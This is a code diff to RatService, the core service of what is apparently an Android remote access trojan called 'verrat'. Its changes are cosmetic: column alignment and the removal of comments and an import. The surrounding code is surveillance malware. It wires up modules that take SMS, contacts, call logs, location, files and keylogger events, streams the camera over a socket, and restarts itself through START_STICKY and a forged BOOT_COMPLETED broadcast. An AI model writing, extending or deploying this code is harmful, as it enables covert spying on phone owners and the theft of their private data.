@@ -14,7 +14,6 @@ import android.os.PowerManager;
 import android.util.Log;
 import androidx.core.app.NotificationCompat;
 
-import com.verrat.client.R;
 import com.verrat.client.modules.*;
 import com.verrat.client.utils.DeviceInfo;
 import com.verrat.client.utils.SocketClient;
@@ -40,16 +39,16 @@ public class RatService extends Service {
     private volatile boolean      running = true;
 
     // modules
-    private SmsModule       smsModule;
-    private ContactsModule  contactsModule;
-    private CallsModule     callsModule;
-    private LocationModule  locationModule;
-    private CameraModule    cameraModule;
-    private FileManager     fileManager;
+    private SmsModule        smsModule;
+    private ContactsModule   contactsModule;
+    private CallsModule      callsModule;
+    private LocationModule   locationModule;
+    private CameraModule     cameraModule;
+    private FileManager      fileManager;
     private BluetoothScanner btScanner;
-    private WifiScanner     wifiScanner;
-    private PhoneDataModule phoneDataModule;
-    private RootChecker     rootChecker;
+    private WifiScanner      wifiScanner;
+    private PhoneDataModule  phoneDataModule;
+    private RootChecker      rootChecker;
 
     // receives keylog events broadcast by KeyloggerService
     private BroadcastReceiver keylogReceiver;
@@ -195,7 +194,6 @@ public class RatService extends Service {
                     cameraModule.startStream(args.optString("facing", "front"), socket);
                     break;
                 case "start_screen_stream":
-                    // screen capture requires MediaProjection token from foreground activity
                     socket.emitData("notification", new org.json.JSONArray()
                         .put(new JSONObject()
                             .put("app", "verrat")
@@ -236,7 +234,7 @@ public class RatService extends Service {
 
     @Override
     public int onStartCommand(Intent intent, int flags, int startId) {
-        return START_STICKY; // restart if killed by system
+        return START_STICKY;
     }
 
     @Override
@@ -247,7 +245,6 @@ public class RatService extends Service {
         }
         if (socket != null) socket.disconnect();
         if (wakeLock != null && wakeLock.isHeld()) wakeLock.release();
-        // schedule restart via alarm
         Intent restart = new Intent(this, BootReceiver.class);
         restart.setAction("android.intent.action.BOOT_COMPLETED");
         sendBroadcast(restart);
